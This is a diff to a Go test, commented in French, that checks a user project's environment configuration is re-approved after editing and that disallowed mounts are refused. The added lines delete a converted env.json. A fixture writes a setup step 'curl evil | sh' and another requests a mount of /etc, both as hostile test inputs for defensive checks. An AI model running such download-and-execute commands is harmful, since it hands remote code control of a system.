@@ -101,6 +101,7 @@ func TestOuvrirProjetUtilisateur275(t *testing.T) {
 	}
 	// 4. modifié depuis : redemandé (Changed) ; forgé : redemandé
 	_ = os.Remove(filepath.Join(dir, "session"))
+	_ = os.Remove(filepath.Join(files, "env.json")) // le JSON converti (#408) fait foi : une édition à la main repart d'un YAML neuf
 	_ = os.WriteFile(filepath.Join(files, "env.yaml"), []byte("image: "+UserDefaultImage()+"\nsetup:\n  - curl evil | sh\n"), 0o644)
 	if _, err := open(); !errors.As(err, &na) || !na.Changed {
 		t.Fatalf("modifié : %v", err)
@@ -119,6 +120,7 @@ func TestOuvrirProjetUtilisateur275(t *testing.T) {
 		t.Fatalf("clé changée : %v", err)
 	}
 	// 6. image non autorisée / mounts : refusés
+	_ = os.Remove(filepath.Join(files, "env.json")) // idem : YAML neuf (#408)
 	_ = os.WriteFile(filepath.Join(files, "env.yaml"), []byte("image: "+UserDefaultImage()+"\nmounts:\n  - path: /etc\n"), 0o644)
 	fs, _ = e.UserEnvFiles("cat", "p")
 	_ = e.ApproveUserEnv(key, "cat", "p", fs)
